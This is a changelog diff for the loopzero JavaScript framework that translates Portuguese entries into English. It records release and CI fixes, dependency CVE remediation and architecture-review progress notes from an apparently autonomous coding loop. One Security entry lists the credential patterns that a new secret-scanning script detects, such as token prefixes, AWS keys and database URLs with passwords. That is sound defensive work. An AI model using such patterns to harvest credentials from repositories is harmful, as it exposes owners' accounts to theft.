+- `/code-quality` (and the `/plan-confidence` gate that merges it) stopped failing with **massive false positives** caused by a `knip.json` misconfigured for the real monorepo: the dead-code detector scanned `.claude/knowledge-base/references/` (read-only study clones; it reported as many as 36,867 dead-code "findings" from `mastra`/`astro`/`next.js` etc.) and did not declare the `packages/{http,agents,create-loopzero}` workspaces, mis-flagging scaffolding templates, examples and alternative-runtime adapters as dead code. Fixed: `knip.json` gained a global `ignore` (`.claude/**`, `**/templates/**`, `**/examples/**`, `**/tests/**`, `**/fixtures/**`, benchmarks) + the 3 missing workspaces with their real entry points (incl. the `bun.ts`/`deno.ts` adapters). The symbol-fabrication detector (D2) now also skips `fixtures/` (test scaffolding with synthetic imports, e.g. Vite virtual modules), in line with the `referencia/` skip. Result: dead-code 36,867→0, verdict FAIL_HARD→PASS. (V4-A tooling fix)
+- Removed the dead barrel `packages/loopzero/src/cli/cleanup/index.ts` (a redundant re-export with no importer; consumers use `./cleanup.js` directly; it was not in `exports`). (V4-A cleanup)
+- README: fixed the published versions in the package table (they were outdated and misled the reader): `loopzero` 0.4.0→**0.6.1**, `loopzero-http` 0.5.0→**0.5.4**, `create-loopzero` 0.8.0→**1.0.15**, `loopzero-sdk` 1.7.0→**2.0.1** (3 occurrences). `loopzero-agents` (0.4.0) was already correct. Numbers checked against npm. (#arch-report-cleanup)
+- README: test counters fixed with real measured numbers (badge "566"/Status "635+" were wrong and inconsistent): **717** total (395 `loopzero-http` + 239 `loopzero-agents` + 77 `create-loopzero` + 6 E2E); architecture diagram updated (http 329→395, agents 237→239). Sibling package versions (auth/plugins/gateways/sdk-*) audited against npm and were already correct. (#arch-report-cleanup)
+- `release.yml` now updates npm (`npm install -g npm@latest`) before publishing. Node 22 ships npm 10.x, which signs provenance but does **not** authenticate via OIDC trusted-publisher (tokenless publish requires npm ≥ 11.5.1); without this, `changeset publish` returned `E404` on the `PUT` even with trusted-publisher configured. (#arch-report-cleanup)
+- `release.yml` now uses `version: pnpm version-packages` (not `pnpm changeset version`). Bumping `packages/loopzero/package.json` triggers the pre-commit `check:templates` gate; without running `sync:templates` first, the `changesets/action` "Version Packages" commit was rejected with "Template drift detected". The `version-packages` script (`changeset version && pnpm sync:templates`) already existed for this. (#arch-report-cleanup)
+- CI release/build OOM: `release.yml`, `ci.yml` and `release-coordinated.yml` now set `NODE_OPTIONS=--max-old-space-size=8192` workflow-wide. The `loopzero` `pnpm build` (tsup generating DTS for ~24 entrypoints in one worker) blew the runner's default heap with `ERR_WORKER_OUT_OF_MEMORY`, making `release.yml` fail **before** `changesets/action` (which is why the 0.6.1 "Version Packages" PR was not created, and the release runs for #7/#8 had already failed for the same reason). Pre-existing infra bug, unrelated to the code changes. (#arch-report-cleanup)
 
 ### Security
 
-- Reduzidas as vulnerabilidades reportadas por `pnpm audit` de **26 para 6**. O `pnpm -r update` fechou os CVEs de `vite` (`server.fs.deny` bypass + NTLMv2 disclosure), `ws` (DoS por fragmentos), `react-router` (CSRF em PUT/PATCH/DELETE), `form-data`, `js-yaml`/swagger-parser, `undici`/wrangler e `@babel/core`. Adicionado override escopado `eslint-plugin-sonarjs>minimatch: ^10.2.3` (sobe 10.1.2→10.2.5, mesma major) para fechar 3 ReDoS de `minimatch` sem prender o `minimatch@3` legado de outras libs. Os 6 findings restantes (`valibot` 0.42 via `loopzero-ui`; `esbuild`/`uuid`/`js-yaml` via `drizzle-kit`/`autocannon`/`changesets`) exigem **major bump em dependência transitiva de dev/fixture** e são deixados como risco aceito — todos sem caller de produção exposto; o fix correto é upstream (bump dos siblings/ferramentas), não um override que quebraria o pacote-pai. (#deps-update-2026-06-19)
+- Reduced the vulnerabilities reported by `pnpm audit` from **26 to 6**. `pnpm -r update` closed the CVEs in `vite` (`server.fs.deny` bypass + NTLMv2 disclosure), `ws` (DoS via fragments), `react-router` (CSRF on PUT/PATCH/DELETE), `form-data`, `js-yaml`/swagger-parser, `undici`/wrangler and `@babel/core`. Added a scoped override `eslint-plugin-sonarjs>minimatch: ^10.2.3` (raises 10.1.2→10.2.5, same major) to close 3 `minimatch` ReDoS without pinning the legacy `minimatch@3` used by other libs. The 6 remaining findings (`valibot` 0.42 via `loopzero-ui`; `esbuild`/`uuid`/`js-yaml` via `drizzle-kit`/`autocannon`/`changesets`) require a **major bump in a transitive dev/fixture dependency** and are left as accepted risk, none with an exposed production caller; the correct fix is upstream (bumping the siblings/tools), not an override that would break the parent package. (#deps-update-2026-06-19)
 - Implemented the missing `scripts/prevent-secrets.sh` — the CI "Secret scan" job and the `.githooks/pre-commit` GATE 1 both invoked it, but the script was never committed, so the CI step failed with exit 127 (`command not found`) and local commits silently skipped secret scanning. The new scanner runs `git grep` once over tracked text files for high-confidence patterns (PEM private keys, `npm_`/`ghp_`/`gho_`/`ghs_`/`github_pat_`/`glpat-` tokens, `AKIA`/`ASIA` AWS keys, `sk_live_`/`rk_live_` Stripe, `xox*` Slack, `AIza` Google, and `postgres://user:pass@` URLs), honors an inline `pragma: allowlist secret` escape, skips env-interpolated values + placeholder DB creds, and — critically — distinguishes "no matches" (clean) from a `git grep` error (exit > 1) so a tooling failure can never be silently treated as clean. (#release-0.6.0)
 
 ## [0.6.0] - 2026-06-17
@@ -6680,21 +6680,21 @@ Iter 76 verified 2 additional dogfood phases against existing in-loop evidence �
 - **Phase 21 Regression Check (PASS-SHARDED + partial Playwright):** `pnpm test` whole-repo single-process OOMs at >8GB heap, but **sharded 4/4 equivalent = 459/464 files / 3896 PASSED / 0 FAILED / 18 honest-skips in 6.4 min** per `cc0fe48` + `2a9aabd` is the canonical equivalent. Playwright `pnpm test:e2e` is PARTIAL due to pre-existing `devalue` Vite optimizeDeps resolution issue at `fixtures/template-default/node_modules/loopzero/node_modules/devalue` (pnpm hoist + workspace-link interaction; env-level, NOT plan-introduced).
 - **Out-of-loop remaining (4 categories per halt-loop driver pause conditions lines 78-84):** Phase 5 Chat LLM smoke (OPENROUTER_API_KEY/ANTHROPIC_API_KEY), Phase 9 E2E Playwright (devalue fixture env issue), Phase 10 HMR (Chrome MCP visual), Phase 13 Auth System (OAuth provider creds).
 
-### Added (Plan loopzero-arch-gaps-implementation — loop-architecture-review FULL MODE COMPLETE — NOTA 4.1/5.0 ≥ DoD threshold ✅)
+### Added (Plan loopzero-arch-gaps-implementation — loop-architecture-review FULL MODE COMPLETE — SCORE 4.1/5.0 ≥ DoD threshold ✅)
 
-🎯🎯🎯 **DoD GATE FULLY SATISFIED.** Iter 75 drove Phase 6 (report-writer) full-mode re-run. **`<promise>ARCHITECTURE REVIEW COMPLETE</promise>` emitted with media ponderada 4.1/5.0 ≥ 4.0 threshold = PASS.** Exact match to `f819edd` evidence-chain projection (forecast: 4.1, actual: 4.1). (#arch-gaps-implementation)
+🎯🎯🎯 **DoD GATE FULLY SATISFIED.** Iter 75 drove Phase 6 (report-writer) full-mode re-run. **`<promise>ARCHITECTURE REVIEW COMPLETE</promise>` emitted with weighted average 4.1/5.0 ≥ 4.0 threshold = PASS.** Exact match to `f819edd` evidence-chain projection (forecast: 4.1, actual: 4.1). (#arch-gaps-implementation)
 
-- **Final NOTA verdict per dimension** (vs June 5 baseline 3.5):
-  - Disciplina cycles + type safety: **5.0** (unchanged — 0 cycles, 0 any, 86/86 eslint-disable justified)
-  - Escolhas macro de stack: **4.5** (unchanged — T0.1 ADR-0028 R3a confirmed)
-  - **Design do contrato Plugin: 2.5 → 4.0** ✅ (T3.1 Object.create scope = Fastify Mediator pattern shipped)
-  - **Coerência de boundary runtime: 2.5 → 4.0** ✅ (T5a Phase 5a + R3a Web standards + wrangler smoke 3/3 GREEN)
-  - **Completude de migrações declaradas: 3.0 → 3.5** (T4.1 G5 codemod applied; capped at 3.5 because Phase 3 caught envelopeCodeToStatus admitted-but-undeleted DRY duplication)
-  - **Cohesão interna de módulos: 3.0 → 4.5** ✅ (Phase 2 T2.1-T2.6 6/6 mechanical smells addressed)
-  - Documentação arquitetural: **4.5 → 4.0** (NEW doc-drift findings FO-10 + AF-4 surfaced — architecture.md v3.2 patch needed)
-  - Honestidade do auto-relato: **3.5** (Phase 4 surfaced 4 honest re-classifications vs June 5 errors)
-  - Adoção real: **3.0** (unchanged — needs sibling+community signals)
-- **MÉDIA PONDERADA: 4.1 / 5.0** ← headline DoD verdict
+- **Final SCORE verdict per dimension** (vs June 5 baseline 3.5):
+  - Cycle discipline + type safety: **5.0** (unchanged — 0 cycles, 0 any, 86/86 eslint-disable justified)
+  - Macro stack choices: **4.5** (unchanged — T0.1 ADR-0028 R3a confirmed)
+  - **Plugin contract design: 2.5 → 4.0** ✅ (T3.1 Object.create scope = Fastify Mediator pattern shipped)
+  - **Runtime boundary coherence: 2.5 → 4.0** ✅ (T5a Phase 5a + R3a Web standards + wrangler smoke 3/3 GREEN)
+  - **Completeness of declared migrations: 3.0 → 3.5** (T4.1 G5 codemod applied; capped at 3.5 because Phase 3 caught envelopeCodeToStatus admitted-but-undeleted DRY duplication)
+  - **Internal module cohesion: 3.0 → 4.5** ✅ (Phase 2 T2.1-T2.6 6/6 mechanical smells addressed)
+  - Architecture documentation: **4.5 → 4.0** (NEW doc-drift findings FO-10 + AF-4 surfaced — architecture.md v3.2 patch needed)
+  - Self-report honesty: **3.5** (Phase 4 surfaced 4 honest re-classifications vs June 5 errors)
+  - Real adoption: **3.0** (unchanged — needs sibling+community signals)
+- **WEIGHTED AVERAGE: 4.1 / 5.0** ← headline DoD verdict
 - **Artifacts shipped under `architecture-output/`:**
   - `final_report.md` — 715-line consolidated full-mode report (12 sections)
   - `figures/severity_distribution.svg` (5.0 KB) — re-rendered with full counts
@@ -6718,7 +6718,7 @@ Iter 76 verified 2 additional dogfood phases against existing in-loop evidence �
   - Test-suite deep-read coverage 38.44% (production-source coverage effectively 100%)
   - `ls-lint` binary not installed (manual Pass A classifier used)
   - Sibling workspaces (`loopzero-sdk/`, `loopzero-ui/`, `loopzero-plugins/`) not reviewed (separate repos)
-- **Plan v1.2 Global DoD bullet "Re-run `loop-architecture-review --mode=full` retorna nota ≥4.0/5":** ✅ **NOW FULLY SATISFIED.** Closure summary updated from ⏳ PARTIAL → ✅ FULL PASS.
+- **Plan v1.2 Global DoD bullet "Re-run `loop-architecture-review --mode=full` returns score ≥4.0/5":** ✅ **NOW FULLY SATISFIED.** Closure summary updated from ⏳ PARTIAL → ✅ FULL PASS.
 
 ### Added (Plan loopzero-arch-gaps-implementation — loop-architecture-review Phase 5 dependencies extended in-loop — 0 CYCLES VERIFIED)
 
@@ -6779,13 +6779,13 @@ Iter 72 drove Phase 3 (principles-auditor) against the same DB to extend coverag
   2. `cli/` deep-imports 43 paths from `server/` at `packages/loopzero/src/cli/commands/start/index.ts:18` + siblings. Violates architecture.md INVIOLABLE invariant #3 "public API only flows through barrels". cli has I=1.00 (most unstable).
   3. `envelopeCodeToStatus` duplicated verbatim across `packages/loopzero/src/server/http/handle-request-error.ts:175` + `packages/loopzero/src/server/web-handler.ts:262-293`. Source comment ADMITS the duplication ("MUST stay in sync — Phase G slice 4/N may consolidate"). Real DRY violation; tracked.
 - **Positive observations (info-tier):** 0 truly-empty catches; 0 `|| true`; 0 generic Exception catches; 0 `as any`/`@ts-ignore`/`@ts-expect-error` in production; 4 TODO markers total (2 inside template literals); 0 generic identifiers (foo/bar/baz/qux).
-- **Engineering culture signal:** 4 of 8 medium+ findings are SELF-TRACKED in source comments referencing future refactor slots. Transparent technical-debt accounting per Inquebrável Rule 3.
+- **Engineering culture signal:** 4 of 8 medium+ findings are SELF-TRACKED in source comments referencing future refactor slots. Transparent technical-debt accounting per Unbreakable Rule 3.
 - **Coverage:** 20 deep-read + 815 sampled = 835/835 active = 1.00 headline coverage (gate ≥ 0.40 PASSED); coverage_pct_deep_read = 0.024 (below the suggested 0.40 but sampling-strategy meeting note documents the trade-off).
 - **Quality gate Phase 3:** 0.88/1.00 PASSED.
 
-### Added (Plan loopzero-arch-gaps-implementation — loop-architecture-review structure mode COMPLETE — NOTA 4.0/5.0 ≥ DoD threshold)
+### Added (Plan loopzero-arch-gaps-implementation — loop-architecture-review structure mode COMPLETE — SCORE 4.0/5.0 ≥ DoD threshold)
 
-Iter 71 drove Phase 6 (report-writer) to completion. `<promise>ARCHITECTURE REVIEW COMPLETE</promise>` emitted. **Headline DoD verdict: media ponderada 4.0/5.0** ≥ 4.0 threshold = **PASS** for structure mode. (#arch-gaps-implementation)
+Iter 71 drove Phase 6 (report-writer) to completion. `<promise>ARCHITECTURE REVIEW COMPLETE</promise>` emitted. **Headline DoD verdict: weighted average 4.0/5.0** ≥ 4.0 threshold = **PASS** for structure mode. (#arch-gaps-implementation)
 
 - **`architecture-output/final_report.md`** — 15 sections (12 required + 5a/5b sub-sections + Appendix). Top 3 architectural risks all medium-severity heuristic-tier (FO-10 doc drift, FO-7 test type folder dupe, FO-1 server/ god_folder file-count signal w/ bounded interpretation). Zero critical + zero high findings.
 - **`architecture-output/figures/severity_distribution.svg`** (3.5 KB) — bar chart from folder_observations.
@@ -6794,7 +6794,7 @@ Iter 71 drove Phase 6 (report-writer) to completion. `<promise>ARCHITECTURE REVI
 - **`architecture-output/adr-suggestions/0002-consolidate-tests-type-and-tests-types-singular-wins.md`** (3.7 KB MADR 3.0) — addresses FO-7 test type folder consolidation.
 - **Quality gates DB:** 3 rows (Phase 1 score=100, Phase 2 score=92, Phase 6 score=95) all `passed`.
 - **DB final counts:** 14 modules + 871 files_inventoried + 13 folder_observations + 2 naming_violations + 5 architectural_findings + 0 cycles + 1 tool_run + 3 quality_gates.
-- **Honest scope:** structure mode covers Phases 1+2+6 only. Phases 3 (principles), 4 (patterns), 5 (dependencies), 5.5 (SOTA) explicitly NOT executed per mode contract — projected 4.1 in full mode per `f819edd` evidence chain. The plan's DoD bullet "Re-run loop-architecture-review --mode=full retorna nota ≥4.0/5" is **PARTIALLY satisfied** (structure mode 4.0 ≥ 4.0); full-mode re-run still pending for the remaining 4 dimensions (a strict superset; structure findings carry through).
+- **Honest scope:** structure mode covers Phases 1+2+6 only. Phases 3 (principles), 4 (patterns), 5 (dependencies), 5.5 (SOTA) explicitly NOT executed per mode contract — projected 4.1 in full mode per `f819edd` evidence chain. The plan's DoD bullet "Re-run loop-architecture-review --mode=full returns score ≥4.0/5" is **PARTIALLY satisfied** (structure mode 4.0 ≥ 4.0); full-mode re-run still pending for the remaining 4 dimensions (a strict superset; structure findings carry through).
 - **Closure summary updated:** `docs/audit/arch-gaps-plan-closure-summary-2026-06-07.md` DoD gate row promoted from ⏳ UNRUN → ✅ PARTIAL PASS (structure mode 4.0).
 
 ### Added (Plan loopzero-arch-gaps-implementation — loop-architecture-review Phase 2 structure COMPLETE in-loop)
@@ -6910,7 +6910,7 @@ Extends `docs/audit/arch-gaps-dogfood-partial-2026-06-07.md` from 14/22 to 20/22
   - **22.1 Route Manifest** — `regression-6-route-manifest-static-imports.test.ts` + `devtools-route-manifest.test.ts`.
   - **22.2 File Upload (Multipart/FormData)** — `fixture-multipart-upload.test.ts`.
   - **22.3 Catch-all Routes** — `catchall-routes.test.ts`.
-  - **22.4 Middleware Composável** — `define-middleware.test.ts` + `middleware-composable.test.ts` + `api-middleware-coverage.test.ts`.
+  - **22.4 Composable Middleware** — `define-middleware.test.ts` + `middleware-composable.test.ts` + `api-middleware-coverage.test.ts`.
   - **22.5 Structured Logging** — already verified via Phase 8 live prod-server JSON log line + reinforced by 22.4 middleware tests.
   - **22.6 Audit Log** — `audit-log.test.ts` + `audit-log-wiring.test.ts`.
 
@@ -6956,10 +6956,10 @@ The DoD gate "Dogfood QA PASS — dogfood full health score ≥70, zero CRITICAL
 
 ### Changed (Plan loopzero-arch-gaps-implementation — loop-architecture-review DoD evidence chain — pre-plan → post-plan delta documented)
 
-The DoD gate "Re-run `loop-architecture-review --mode=full` retorna nota ≥4.0/5" cannot safely run nested inside this active arch-gaps halt-loop per `rules/loop-engine-convention.md` ("Multiple concurrent ralph-loops on overlapping state. They will conflict."). Per Rule 3 (extreme honesty), this commit makes the situation transparent: it ships an evidence-chain document that maps the prior 2026-06-05 audit's "Pra alcançar 4.0" + "Pra alcançar 4.5" blockers to the specific session commits that address each one. The next dedicated session (or human running the gate) has a precise verification baseline. (#arch-gaps-implementation)
+The DoD gate "Re-run `loop-architecture-review --mode=full` returns score ≥4.0/5" cannot safely run nested inside this active arch-gaps halt-loop per `rules/loop-engine-convention.md` ("Multiple concurrent ralph-loops on overlapping state. They will conflict."). Per Rule 3 (extreme honesty), this commit makes the situation transparent: it ships an evidence-chain document that maps the prior 2026-06-05 audit's "To reach 4.0" + "To reach 4.5" blockers to the specific session commits that address each one. The next dedicated session (or human running the gate) has a precise verification baseline. (#arch-gaps-implementation)
 
 - **`docs/audit/arch-gaps-loop-architecture-review-delta-2026-06-07.md` NEW** — comprehensive mapping:
-  - Prior verdict (3.5 média ponderada) cited verbatim from `architecture-output/consolidated_final_report.md` § 5.
+  - Prior verdict (3.5 weighted average) cited verbatim from `architecture-output/consolidated_final_report.md` § 5.
   - Per-dimension lift expected:
     - **Plugin contract** (prior 2.5) — closed by T3.1 Object.create(parent) Fastify-style scope. Test evidence: `tests/integration/plugin-scope-encapsulation.test.ts` + `tests/fixtures/plugin-scope-{A,B}/`.
     - **Boundary runtime** (prior 2.5) — closed by ADR-0028 R3a + T5a.2 Phases A-H (47 commits) + T5a.1 AC#3 CF Workers wrangler smoke (`30a1d12`). Evidence: 3/3 GREEN `wrangler-smoke.test.ts` + `r3a-web-crypto-migration-leaf.test.ts` invariant + `r3a-emitted-bundle-node-free.test.ts` empirical bundle proof.
@@ -7451,7 +7451,7 @@ Per the 25-commit autonomous halt-loop session driven by `.claude/halt-loop-prom
   - **7 architectural decisions locked**: ADR-0028 R3a; C1 plugin scope encapsulation; C2 envelope coverage via G5 D3 (NOT class deletion); C3 runtime-portability + SHAPE refactor split; `executeWebRequest` Web-Standards entry-point; T2.5 sub-package exports BREAKING; `LOOPZERO_SKIP_NATIVE_PREFLIGHT` env-var escape hatch.
   - **Out-of-loop work enumerated**: T5a.2 Phases B-H (9-10 sessions), `dogfood full` (needs LLM creds + Chrome MCP), `loop-architecture-review --mode=full` re-run (dedicated multi-agent session).
   - **10 verification commands** the user can run to re-validate every shipped surface (depcruise, typecheck, the 8 critical test files, broad-sweep baseline).
-  - **Honest framing about completion promise**: deliberately NOT emitted per Rules 1 + 3 Inquebráveis because T5a.2 + dogfood + loop-arch re-run remain out-of-loop. Audit preserves the discipline rather than emit a false `<promise>` statement.
+  - **Honest framing about completion promise**: deliberately NOT emitted per Unbreakable Rules 1 + 3 because T5a.2 + dogfood + loop-arch re-run remain out-of-loop. Audit preserves the discipline rather than emit a false `<promise>` statement.
 
 ### Added (Plan loopzero-arch-gaps-implementation R3a invariant — emitted-bundle empirical proof)
 
@@ -7511,7 +7511,7 @@ Per Phase 6 broad-suite empirical sweep. **The last cross-cutting integration te
 
 ### Fixed (Plan loopzero-arch-gaps-implementation Phase 6 follow-up — stale source-path references from T2.2 + T2.6 refactors)
 
-Per the broad-suite empirical sweep diagnosed in Phase 6 audit. **Two real plan-introduced regressions** surfaced where structural tests held stale source-path references to files that moved during the M3-M6 mecânicos. Per Rule 3 (extreme honesty) these were MY regressions to fix. (#arch-gaps-implementation)
+Per the broad-suite empirical sweep diagnosed in Phase 6 audit. **Two real plan-introduced regressions** surfaced where structural tests held stale source-path references to files that moved during the M3-M6 mechanical refactors. Per Rule 3 (extreme honesty) these were MY regressions to fix. (#arch-gaps-implementation)
 
 - **`tests/integration/dev-openapi-emit.test.ts` (T2.6 regression — vite-plugin/index.ts boy-scout refactor)** — 3 source-string assertion tests expected `resolvedOpenApi !== undefined` + `reEmitOpenApi(` + `server.watcher.on(` patterns to live in `packages/loopzero/src/vite-plugin/index.ts`. Post-T2.6 (commit `2850377`), those patterns live in the extracted `configure-server-hook.ts` (which owns the entire `configureServer` body — 60% of vite-plugin/index.ts moved into 4 sibling hook bodies). Test target updated to `configure-server-hook.ts` with inline rationale linking back to T2.6 + audit doc. The third test's intent ("co-locates emit + watcher inside configureServer") is preserved by reading the `runConfigureServer` function position. **7/7 GREEN** (was 4/7).
 - **`tests/integration/start-storage-manager-shutdown.test.ts` (T2.2 regression — cli/commands/start/ subfolder)** — 3 source-string assertion tests targeted `cli/commands/start.ts` + `cli/commands/start-graceful-shutdown.ts`. Post-T2.2 (commit `54a5a3d`), those files moved to `start/index.ts` + `start/graceful-shutdown.ts` (prefix dropped per the subfolder convention). Test targets updated; inline rationale links back to T2.2. **8/8 GREEN** (was 5/8).
@@ -7578,8 +7578,8 @@ Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loo
   - **Pre-existing failures categorized:** ~15-16 tests fail with `[loopzero preflight] native binding abi mismatch detected (node v22.22.2, abi 127) — better-sqlite3`. Documented Node-version drift, pre-existing for the entire session, NOT caused by this plan. Recovery: `nvm use` + `pnpm rebuild better-sqlite3` per CLAUDE.md "Native bindings discipline" section.
   - **Task-by-task verdict:** 16/18 plan tasks SHIPPED end-to-end with atomic commits (T0.1 through T5a.1 audit). Phase 6 partially closed via this audit; the `dogfood full` skill + `loop-architecture-review --mode=full` re-run are blocked on out-of-loop infra.
   - **Out-of-loop pause conditions documented:** `dogfood full` (CLI start blocked by better-sqlite3 ABI; needs real LLM API key + Chrome MCP + real Postgres + Cloudflare credentials per template), `loop-architecture-review --mode=full` (multi-agent pipeline, ~10-30 min dedicated session), CF Workers wrangler smoke (Cloudflare credentials — driver pause condition).
-  - **Recommendations for dedicated post-loop session:** native binding alignment via `nvm use` + `pnpm rebuild`; `dogfood full` with credentials; `loop-architecture-review --mode=full` re-run with goal nota ≥ 4.0/5; T5a.2 IncomingMessage→Request SHAPE refactor (1-2 sprints estimated).
-  - **Completion promise held back honestly per Rules 1 + 3 Inquebráveis:** the driver completion promise is NOT emitted because T5a.2 SHAPE refactor + `dogfood full` health ≥ 70 + `loop-architecture-review` re-run nota ≥ 4.0/5 are all out-of-loop scope. The audit preserves promise discipline rather than emit a false `<promise>` statement.
+  - **Recommendations for dedicated post-loop session:** native binding alignment via `nvm use` + `pnpm rebuild`; `dogfood full` with credentials; `loop-architecture-review --mode=full` re-run with goal score ≥ 4.0/5; T5a.2 IncomingMessage→Request SHAPE refactor (1-2 sprints estimated).
+  - **Completion promise held back honestly per Unbreakable Rules 1 + 3:** the driver completion promise is NOT emitted because T5a.2 SHAPE refactor + `dogfood full` health ≥ 70 + `loop-architecture-review` re-run score ≥ 4.0/5 are all out-of-loop scope. The audit preserves promise discipline rather than emit a false `<promise>` statement.
 
 ### Changed (Plan loopzero-arch-gaps-implementation T5a.1 — Phase 5a progress audit + invariant guards)
 
@@ -7588,7 +7588,7 @@ Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loo
 - **`docs/audit/arch-gaps-phase5a-progress-2026-06-06.md` NEW** — comprehensive progress audit categorizing the remaining `node:*` consumers in `packages/loopzero/src/server/` into:
   - **Category A — Type-only imports (runtime-clean):** all 24 `node:http` imports today are `import type` — TypeScript erases them at build, so the emitted JS contains zero `node:http` references. CF Workers / Bun / Deno bundlers don't see them. The plan's strict-grep AC#1 ("0 imports node:*") is reframed to distinguish type-only vs runtime imports; the SEMANTIC R3a goal (runtime portability) is satisfied for these files today.
   - **Category B — Legitimately Node-only at scanner/build/static-file boundary per ADR-0028:** scanners (`scan/*`, `_internal/scan-walker.ts`), build-time manifest writers (`_internal/atomic-write.ts`), boot-time wiring (`http/middleware-runner.ts`, `http/error-pages.ts`), static-file server (`http/static.ts`), cron adapter translators (`cron/adapter-translators.ts`), module loader (`scan/module-loader.ts`), Busboy multipart parser (`body-parser.ts` — Web alternative `body-parser-web.ts` already ships at zero `node:*`). These 16 files are intentionally Node-bound and a future "extract Node adapter" task per ADR-0028 will relocate them to `adapters/node/` rather than rewrite them.
-  - **Category C — IncomingMessage→Request SHAPE refactor (multi-session future work):** the 24 type-only imports represent SHAPE coupling. Migrating to Web `Request`/`Response` shape is the genuine T5a.2 work — plan v1.2 itself documents this as "Massivo. Blast radius alto" + "Pode levar 1-2 sprints". Out-of-loop autonomous scope per driver pause condition (CF Workers credentials required for end-to-end smoke).
+  - **Category C — IncomingMessage→Request SHAPE refactor (multi-session future work):** the 24 type-only imports represent SHAPE coupling. Migrating to Web `Request`/`Response` shape is the genuine T5a.2 work — plan v1.2 itself documents this as "Massive. High blast radius" + "May take 1-2 sprints". Out-of-loop autonomous scope per driver pause condition (CF Workers credentials required for end-to-end smoke).
 - **`tests/unit/r3a-web-crypto-migration-leaf.test.ts`** — extended with 2 NEW invariant guards that fire on regression:
   - **Guard 1:** `zero runtime (non-type) node:http imports in server/` — catches any future change that adds `import { X } from 'node:http'` (vs the safe `import type { X } from 'node:http'`).
   - **Guard 2:** `zero runtime node:* imports in server/ outside the documented Node-only leaves` — uses an explicit allowlist of 16 files (Category B above). Any new file appearing with a runtime `node:*` import OUTSIDE the allowlist is a regression that fails CI. The allowlist is the executable spec of the Node-adapter scope per ADR-0028.
@@ -7643,9 +7643,9 @@ Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loo
 
 ### Changed (Plan loopzero-arch-gaps-implementation T5a.1a — Web Crypto migration: leaf-first slice 1/N)
 
-Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 5a T5a.1 Task #3 ("Refactor em ordem de dependência (leaves primeiro)"). **PARTIAL progress on C3 critical** — first incremental slice of the multi-iteration R3a Web Standards migration per [ADR-0028](docs/adr/0028-multi-runtime-strategy.md). (#arch-gaps-implementation)
+Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 5a T5a.1 Task #3 ("Refactor in dependency order (leaves first)"). **PARTIAL progress on C3 critical** — first incremental slice of the multi-iteration R3a Web Standards migration per [ADR-0028](docs/adr/0028-multi-runtime-strategy.md). (#arch-gaps-implementation)
 
-**Honest framing (per Rule 3 Inquebrável):** the full T5a.1 scope (42 files in `packages/loopzero/src/server/` importing from `node:crypto`/`node:fs`/`node:http`/`node:path`/`node:url`/`node:module` to be rewritten as Web Standards) is too large for a single autonomous iteration AND has a documented pause condition (CF Workers `wrangler dev` smoke requires Cloudflare account credentials that are out-of-loop scope per driver `implement-arch-gaps.md` Pause conditions). The plan's own Task #3 explicitly mandates incremental leaf-first refactor. This iteration ships the smallest safe slice: **2 of 8 `node:crypto` consumers** (the two PURE-LEAF files with zero public API change).
+**Honest framing (per Unbreakable Rule 3):** the full T5a.1 scope (42 files in `packages/loopzero/src/server/` importing from `node:crypto`/`node:fs`/`node:http`/`node:path`/`node:url`/`node:module` to be rewritten as Web Standards) is too large for a single autonomous iteration AND has a documented pause condition (CF Workers `wrangler dev` smoke requires Cloudflare account credentials that are out-of-loop scope per driver `implement-arch-gaps.md` Pause conditions). The plan's own Task #3 explicitly mandates incremental leaf-first refactor. This iteration ships the smallest safe slice: **2 of 8 `node:crypto` consumers** (the two PURE-LEAF files with zero public API change).
 
 - **`packages/loopzero/src/server/jobs/job-backend-memory.ts`** — `import { randomUUID } from 'node:crypto'` REMOVED. Single call-site swapped to `globalThis.crypto.randomUUID()`. Web Crypto's `randomUUID()` is in every runtime per ADR-0028 (Node 22+ / CF Workers / Bun / Deno / browsers). Zero behavior change (validated by 9/9 existing `tests/unit/job-backend-memory.test.ts` GREEN post-migration).
 - **`packages/loopzero/src/server/observability/trace-context-propagation.ts`** — `import { randomBytes } from 'node:crypto'` REMOVED. Internal `randomHex(bytes)` helper now uses `globalThis.crypto.getRandomValues(new Uint8Array(bytes))` + manual hex encoding (avoids `Buffer.toString('hex')` which is Node-only — CF Workers/Bun/Deno have no Buffer global). All-zeros rejection guard preserved per W3C spec. Zero behavior change (validated by 24/24 existing `tests/unit/trace-context-propagation.test.ts` GREEN post-migration).
@@ -7661,7 +7661,7 @@ Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loo
 
 Per plan [`docs/plans/loopzero-arch-gaps-implementation-plan.md`](docs/plans/loopzero-arch-gaps-implementation-plan.md) v1.2 Phase 4 T4.1. **CLOSES C2 critical** — completes envelope coverage verification for all 29 ad-hoc Error classes. Reconciles plan's T4.1 with G5 D3 architectural decision shipped earlier. (#arch-gaps-implementation)
 
-**Architectural reconciliation (honest framing per Rule 3 Inquebrável):** the T4.1 plan was authored from the architectural-review narrative ("23 classes to migrate to LoopZeroError") which **conflicts** with the G5 D3 ADR (`docs/migration/error-envelope-0-2-to-0-4.md`) that was SHIPPED earlier and is LIVE in production code. G5 D3 explicitly KEEPS class identities in place and translates to envelope at the wire boundary via `serverErrorToEnvelope()` — no invasive call-site rewrites. Under G5 D3, T4.1's true contract becomes envelope-coverage verification (NOT class deletion). The plan's AC#1 ("retorna ≤6 classes after migration") is documented here as REINTERPRETED — it no longer applies under the boundary-translation architecture. AC#3 ("integration test passa para 29 error types") IS satisfied; AC#4 ("migration guide") already shipped via G5 (`docs/migration/error-envelope-0-2-to-0-4.md`).
